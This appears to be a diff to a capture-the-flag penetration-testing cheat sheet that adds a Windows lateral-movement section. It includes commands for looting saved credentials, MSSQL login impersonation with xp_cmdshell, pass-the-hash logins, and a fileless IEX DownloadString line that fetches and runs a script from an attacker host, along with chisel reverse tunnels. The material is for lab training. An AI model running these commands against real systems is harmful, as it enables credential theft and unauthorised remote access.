@@ -249,6 +249,8 @@ scp ./file user@$IP:/tmp/                                    # when you have SSH
 
 **Ask:** What credentials live on this box? Who are the real users? Does any password I've found work somewhere else (another user, SSH, the database, the web app)? What is listening only on localhost?
 
+### LM: Linux
+
 **Loot credentials**
 
 ```bash
@@ -265,6 +267,132 @@ grep -E 'sh$' /etc/passwd
 - Users with a real shell (`sh$`) are the accounts worth targeting.
 
 *Seen in:* [Orion](/writeups/machines/orion/), [Nexus](/writeups/machines/nexus/), [TwoMillion](/writeups/machines/twomillion/) (`.env`), [Silentium](/writeups/machines/silentium/) (`env`), [Spindle](/writeups/machines/spindle/) (`env` held an API key and the internal LiteLLM URL), [DoubleTake](/writeups/machines/doubletake/) (Firefox `logins.json`).
+
+**Reach internal services (port forwarding)**
+
+```bash
+ss -tulnp
+ssh -L 8080:127.0.0.1:8080 user@$IP
+ssh -L 8081:127.0.0.1:8081 -L 4840:127.0.0.1:4840 user@$IP
+```
+
+- `ss -tulnp` TCP + UDP, listening, numeric, with the owning process. Anything on `127.0.0.1` is a lead.
+- `-L <local port>:<host as seen from the target>:<port>` then browse `http://127.0.0.1:8080` on Kali. Repeat `-L` for more ports.
+- No SSH? `chisel`: on Kali `chisel server -p 9001 --reverse`, on the target `chisel client $LHOST:9001 R:8080:127.0.0.1:8080`. For whole subnets (CPTS pivoting), look at ligolo-ng.
+
+*Seen in:* [Silentium](/writeups/machines/silentium/) (Gogs on 3001), [DevHub](/writeups/machines/devhub/) (Jupyter, internal API), [Helix](/writeups/machines/helix/) (OPC UA).
+
+### LM: Windows
+
+Same questions, different syntax:
+
+| On Linux | On Windows |
+| --- | --- |
+| `id` | `whoami /all` |
+| `cat /etc/passwd` | `net user` |
+| `ls /home` | `dir C:\Users` |
+| `~/.bash_history` | `(Get-PSReadLineOption).HistorySavePath` |
+| `grep -ri pass` | `Select-String -Pattern pass` |
+| `2>/dev/null` | `-ErrorAction SilentlyContinue` |
+| `ss -tulnp` | `netstat -ano` |
+| `ps aux` | `tasklist` / `Get-Process` |
+| `su user` | `runas` / `RunasCs` |
+| SSH | WinRM (`evil-winrm`) or RDP (`xfreerdp`) |
+
+**Who to move to**
+
+```powershell
+whoami /all
+net user
+net localgroup administrators
+net localgroup "Remote Management Users"
+net localgroup "Remote Desktop Users"
+dir C:\Users
+```
+
+- `whoami /all` your user, groups and privileges in one go.
+- The groups tell you which door a user can walk through: **Remote Management Users** → WinRM, **Remote Desktop Users** → RDP, **Administrators** → `psexec` / `wmiexec`.
+- `dir C:\Users` everyone who has ever logged in here has a profile folder.
+
+*Seen in:* [Unclaimed](/writeups/machines/unclaimed/) (`net user` + `net localgroup administrators` pointed at `svc_wtbackup` as the next account).
+
+**Find saved credentials**
+
+```powershell
+cmdkey /list
+type (Get-PSReadLineOption).HistorySavePath
+Get-ChildItem C:\inetpub, C:\Users, C:\ProgramData -Recurse -Include *.config,*.ini,*.xml,*.txt,*.kdbx -ErrorAction SilentlyContinue | Select-String -Pattern "pass" -List
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
+```
+
+- `cmdkey /list` credentials Windows saved for other hosts or users.
+- `(Get-PSReadLineOption).HistorySavePath` the PowerShell history file, Windows' `.bash_history`.
+- `Select-String -List` first hit per file (Windows `grep -l`) · `-Include` which extensions to read · `web.config` under `C:\inetpub` often holds a database connection string.
+- `Winlogon` may hold an auto-logon `DefaultUserName` / `DefaultPassword`. **(standard)** for the four above.
+- A database on the box can store credentials for *other* accounts: on Unclaimed, MSSQL's credential store held `svc_wtbackup`'s password, read with PowerUpSQL's `Get-MSSQLCredentialPasswords` (watch for `len()` truncating it; `datalength()` is right).
+
+*Seen in:* [Unclaimed](/writeups/machines/unclaimed/) (MSSQL stored credential).
+
+**MSSQL: move between logins**
+
+```sql
+SELECT DISTINCT b.name FROM sys.server_permissions a JOIN sys.server_principals b ON a.grantor_principal_id = b.principal_id WHERE a.permission_name = 'IMPERSONATE';
+EXECUTE AS LOGIN = 'svc_reports';
+SELECT SYSTEM_USER;
+EXEC xp_cmdshell 'whoami /priv';
+```
+
+- The first query lists the logins you are allowed to impersonate.
+- `EXECUTE AS LOGIN` switches to that login for the rest of the session · `SELECT SYSTEM_USER` confirms who you are now.
+- `xp_cmdshell` runs a Windows command as the SQL Server service account, if that login may use it.
+
+*Seen in:* [Unclaimed](/writeups/machines/unclaimed/) (impersonating `svc_reports`).
+
+**Log in as the next user**
+
+```bash
+evil-winrm -i $IP -u $USER -p "$PASS"
+evil-winrm -i $IP -u $USER -H <NT hash>
+xfreerdp /v:$IP /u:$USER /p:"$PASS" /cert:ignore /dynamic-resolution
+impacket-wmiexec "$DOMAIN/$USER:$PASS@$IP"
+impacket-psexec "$DOMAIN/$USER:$PASS@$IP"
+```
+
+- `evil-winrm` WinRM on 5985 · `-H` pass the hash instead of a password.
+- `xfreerdp` RDP on 3389 · `/cert:ignore` skip the certificate prompt · `/dynamic-resolution` the desktop follows the window size. Sometimes only one of WinRM / RDP lets a user in, so try both.
+- `wmiexec` / `psexec` need local admin: `wmiexec` runs as that user, `psexec` installs a service and gives SYSTEM (louder).
+
+*Seen in:* [Support](/writeups/machines/support/) (`evil-winrm`, later `wmiexec` with a Kerberos ticket), [Unclaimed](/writeups/machines/unclaimed/) (`evil-winrm`), [Touch](/writeups/machines/touch/) (`evil-winrm` refused, `xfreerdp` worked), [Layover](/writeups/machines/layover/) (`xfreerdp`).
+
+**Run a command as another user (standard)**
+
+```powershell
+runas /user:BOX\otheruser cmd.exe
+.\RunasCs.exe otheruser 'Passw0rd!' "cmd /c whoami"
+```
+
+- `runas` asks for the password interactively, so it only works in RDP. In a reverse shell or WinRM, `RunasCs` takes the password as an argument.
+
+**Load tools and reach internal services**
+
+```powershell
+IEX (New-Object Net.WebClient).DownloadString('http://<LHOST>:8000/script.ps1')
+Set-ExecutionPolicy Bypass -Scope Process -Force
+netstat -ano | findstr LISTENING
+tasklist /fi "PID eq 1234"
+.\chisel.exe client <LHOST>:9001 R:8080:127.0.0.1:8080
+```
+
+- `<LHOST>` is your Kali IP: the Kali shell variables don't exist on the target.
+- `IEX (…DownloadString)` loads a script straight into memory, nothing written to disk · `Set-ExecutionPolicy Bypass -Scope Process` lets a downloaded `.ps1` / `.psm1` run in this window only. To copy files, see [Moving files](#n-moving-files) or `evil-winrm`'s `upload`.
+- `netstat -ano` = `ss -tulnp` (`-o` shows the owning PID) · `tasklist /fi "PID eq …"` names the process.
+- `chisel.exe` works the same as on Linux, with the server on Kali.
+
+*Seen in:* [Unclaimed](/writeups/machines/unclaimed/) (`IEX` to load the fixed PowerUpSQL script).
+
+### LM: Crack and reuse
+
+Works the same whatever the target runs: everything here happens on Kali.
 
 **Crack hashes**
 
@@ -296,20 +424,6 @@ nxc smb $IP -u users.txt -p passwords.txt --continue-on-success
 - `-u` / `-p` take a single value *or* a file · `--continue-on-success` keeps going after the first hit.
 
 *Seen in:* [Enigma](/writeups/machines/enigma/), [TwoMillion](/writeups/machines/twomillion/), [Silentium](/writeups/machines/silentium/), [DoubleTake](/writeups/machines/doubletake/) (all password reuse).
-
-**Reach internal services (port forwarding)**
-
-```bash
-ss -tulnp
-ssh -L 8080:127.0.0.1:8080 user@$IP
-ssh -L 8081:127.0.0.1:8081 -L 4840:127.0.0.1:4840 user@$IP
-```
-
-- `ss -tulnp` TCP + UDP, listening, numeric, with the owning process. Anything on `127.0.0.1` is a lead.
-- `-L <local port>:<host as seen from the target>:<port>` then browse `http://127.0.0.1:8080` on Kali. Repeat `-L` for more ports.
-- No SSH? `chisel`: on Kali `chisel server -p 9001 --reverse`, on the target `chisel client $LHOST:9001 R:8080:127.0.0.1:8080`. For whole subnets (CPTS pivoting), look at ligolo-ng.
-
-*Seen in:* [Silentium](/writeups/machines/silentium/) (Gogs on 3001), [DevHub](/writeups/machines/devhub/) (Jupyter, internal API), [Helix](/writeups/machines/helix/) (OPC UA).
 
 ## Privesc: Linux
 
